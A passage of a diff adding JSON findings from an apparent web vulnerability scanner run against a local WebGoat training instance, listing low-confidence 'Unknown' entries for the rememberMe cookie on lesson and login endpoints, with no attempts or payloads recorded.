+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "mutations_count": 0,
+      "indicators": [],
+      "attempts": []
+    },
+    {
+      "url": "http://127.0.0.1:9104/WebGoat/service/lessoninfo.mvc/WebGoatIntroduction.lesson.lesson",
+      "method": "GET",
+      "location": "cookie",
+      "name": "rememberMe",
+      "occurrences": 1,
+      "oob_token": "02963337a11f",
+      "oob_attempts": [],
+      "type": "Unknown",
+      "subtype": null,
+      "confidence": "Low",
+      "exploit_type": null,
+      "suggested_probe": "unknown",
+      "severity": "Low",
+      "severity_note": null,
+      "evidence": "static-only",
+      "notes": "",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "mutations_count": 0,
+      "indicators": [],
+      "attempts": []
+    },
+    {
+      "url": "http://127.0.0.1:9104/WebGoat/service/lessonoverview.mvc/WebGoatIntroduction.lesson",
+      "method": "GET",
+      "location": "cookie",
+      "name": "rememberMe",
+      "occurrences": 1,
+      "oob_token": "a6f4e8fd26f4",
+      "oob_attempts": [],
+      "type": "Unknown",
+      "subtype": null,
+      "confidence": "Low",
+      "exploit_type": null,
+      "suggested_probe": "unknown",
+      "severity": "Low",
+      "severity_note": null,
+      "evidence": "static-only",
+      "notes": "",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "mutations_count": 0,
+      "indicators": [],
+      "attempts": []
+    },
+    {
+      "url": "http://127.0.0.1:9104/WebGoat/service/hint.mvc",
+      "method": "GET",
+      "location": "cookie",
+      "name": "rememberMe",
+      "occurrences": 2,
+      "oob_token": "17e46370bb14",
+      "oob_attempts": [],
+      "type": "Unknown",
+      "subtype": null,
+      "confidence": "Low",
+      "exploit_type": null,
+      "suggested_probe": "unknown",
+      "severity": "Low",
+      "severity_note": null,
+      "evidence": "static-only",
+      "notes": "",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "mutations_count": 0,
+      "indicators": [],
+      "attempts": []
+    },
+    {
+      "url": "http://127.0.0.1:9104/WebGoat/InsecureDeserialization.lesson.lesson",
+      "method": "GET",
+      "location": "cookie",
+      "name": "rememberMe",
+      "occurrences": 1,
+      "oob_token": "3b148d579d76",
+      "oob_attempts": [],
+      "type": "Unknown",
+      "subtype": null,
+      "confidence": "Low",
+      "exploit_type": null,
+      "suggested_probe": "unknown",
+      "severity": "Low",
+      "severity_note": null,
+      "evidence": "static-only",
+      "notes": "",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "mutations_count": 0,
+      "indicators": [],
+      "attempts": []
+    },
+    {
+      "url": "http://127.0.0.1:9104/WebGoat/service/lessoninfo.mvc/InsecureDeserialization.lesson.lesson",
+      "method": "GET",
+      "location": "cookie",
+      "name": "rememberMe",
+      "occurrences": 1,
+      "oob_token": "481f9cfa1b2f",
+      "oob_attempts": [],
+      "type": "Unknown",
+      "subtype": null,
+      "confidence": "Low",
+      "exploit_type": null,
+      "suggested_probe": "unknown",
+      "severity": "Low",
+      "severity_note": null,
+      "evidence": "static-only",
+      "notes": "",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "mutations_count": 0,
+      "indicators": [],
+      "attempts": []
+    },
+    {
+      "url": "http://127.0.0.1:9104/WebGoat/service/lessonoverview.mvc/InsecureDeserialization.lesson",
+      "method": "GET",
+      "location": "cookie",
+      "name": "rememberMe",
+      "occurrences": 3,
+      "oob_token": "4830d1b0bf04",
+      "oob_attempts": [],
+      "type": "Unknown",
+      "subtype": null,
+      "confidence": "Low",
+      "exploit_type": null,
+      "suggested_probe": "unknown",
+      "severity": "Low",
+      "severity_note": null,
+      "evidence": "static-only",
+      "notes": "",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "mutations_count": 0,
+      "indicators": [],
+      "attempts": []
+    },
+    {
+      "url": "http://127.0.0.1:9104/WebGoat/InsecureDeserialization/task",
+      "method": "POST",
+      "location": "cookie",
+      "name": "rememberMe",
+      "occurrences": 1,
+      "oob_token": "8a2690dcc263",
+      "oob_attempts": [],
+      "type": "Unknown",
+      "subtype": null,
+      "confidence": "Low",
+      "exploit_type": null,
+      "suggested_probe": "unknown",
+      "severity": "Low",
+      "severity_note": null,
+      "evidence": "static-only",
+      "notes": "",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "mutations_count": 0,
+      "indicators": [],
+      "attempts": []
+    },
+    {
+      "url": "http://127.0.0.1:9104/WebGoat/registration",
+      "method": "GET",
+      "location": "cookie",
+      "name": "rememberMe",
+      "occurrences": 1,
+      "oob_token": "5ccfae1c5fc6",
+      "oob_attempts": [],
+      "type": "Unknown",
+      "subtype": null,
+      "confidence": "Low",
+      "exploit_type": null,
+      "suggested_probe": "unknown",
+      "severity": "Low",
+      "severity_note": null,
+      "evidence": "static-only",
+      "notes": "",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "mutations_count": 0,
+      "indicators": [],
+      "attempts": []
+    },
+    {
+      "url": "http://127.0.0.1:9104/WebGoat/login?error",
+      "method": "GET",
+      "location": "cookie",
+      "name": "rememberMe",
+      "occurrences": 1,
+      "oob_token": "38e13b55e15a",
+      "oob_attempts": [],
+      "type": "Unknown",
+      "subtype": null,
+      "confidence": "Low",
+      "exploit_type": null,
+      "suggested_probe": "unknown",
+      "severity": "Low",
+      "severity_note": null,
+      "evidence": "static-only",
+      "notes": "",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "mutations_count": 0,
+      "indicators": [],
+      "attempts": []
+    },
+    {
+      "url": "http://127.0.0.1:9104/WebGoat/login",
+      "method": "POST",
+      "location": "cookie",
+      "name": "rememberMe",
+      "occurrences": 1,
+      "oob_token": "42ecdef33759",
+      "oob_attempts": [],
+      "type": "Unknown",
+      "subtype": null,
+      "confidence": "Low",
+      "exploit_type": null,
+      "suggested_probe": "unknown",
+      "severity": "Low",
+      "severity_note": null,
+      "evidence": "static-only",
+      "notes": "",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "mutations_count": 0,
+      "indicators": [],
+      "attempts": []
+    },
+    {
+      "url": "http://127.0.0.1:9104/WebGoat/start.mvc?username=wiener1",
+      "method": "GET",
+      "location": "cookie",
+      "name": "rememberMe",
+      "occurrences": 1,
+      "oob_token": "f71fda48403e",
+      "oob_attempts": [],
+      "type": "Unknown",
+      "subtype": null,
+      "confidence": "Low",
+      "exploit_type": null,
+      "suggested_probe": "unknown",
+      "severity": "Low",
+      "severity_note": null,
+      "evidence": "static-only",
+      "notes": "",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "mutations_count": 0,
+      "indicators": [],
+      "attempts": []
+    },
+    {
+      "url": "http://127.0.0.1:9104/WebGoat/attack?username=wiener1",
+      "method": "GET",
+      "location": "cookie",
+      "name": "rememberMe",
+      "occurrences": 1,
+      "oob_token": "7a6befd42d0b",
+      "oob_attempts": [],
+      "type": "Unknown",
+      "subtype": null,
+      "confidence": "Low",
+      "exploit_type": null,
+      "suggested_probe": "unknown",
+      "severity": "Low",
+      "severity_note": null,
+      "evidence": "static-only",
+      "notes": "",
+      "normalized": [
+        "s3DG6lY4oSMwJp6y1aj/t37WUY4+439XrbF04njIbMqjKKO0CdqI+pyVZxjtChRsYnjhHXz/OoZ0yfER0eWZhrs8urhx2SclkmYQjhbtN1yd7k4ostcC53K5pq/EfBJNZ2GaU9VTat5+yv0ahTEBC8uBQG8uF11t6xswvt2M3a+ojwaV76M3KsZbmAXNgnSEoFhsJSODFdIZp5uH2LndH/h/QuiwNL3SPdfFvSwEDBNCtHt8/lIdnLl8gL7giMvpO6AgYrpYi1ajzZ7+Pyjtzo3uFIzMD9boW5JsKEeWlpcCT7HSWtaCQceMjWV/WywE0eFd6sH0hRU9dtzJoI5m+VuCuHEY1hkzgfLtD79l/+ad+6yRizKTDxazPy5nc4iAYCeCcfDerUX5RCoB3CrlyWqLx45tJu1hvATFqDRq6fgjFifWFdZfaywrRYhMM4KzJNeUtwvOvSB66r1Fr3HnWR0+Q2orjC48F6JgB4oaOjZsxdB2zXFEoJc9tJR+/Vzn2JczlcRJ5r1oT9isfgLMwA=="
+      ],
+      "mutations_count": 0,
+      "indicators": [],
+      "attempts": []
+    }
+  ]
+}
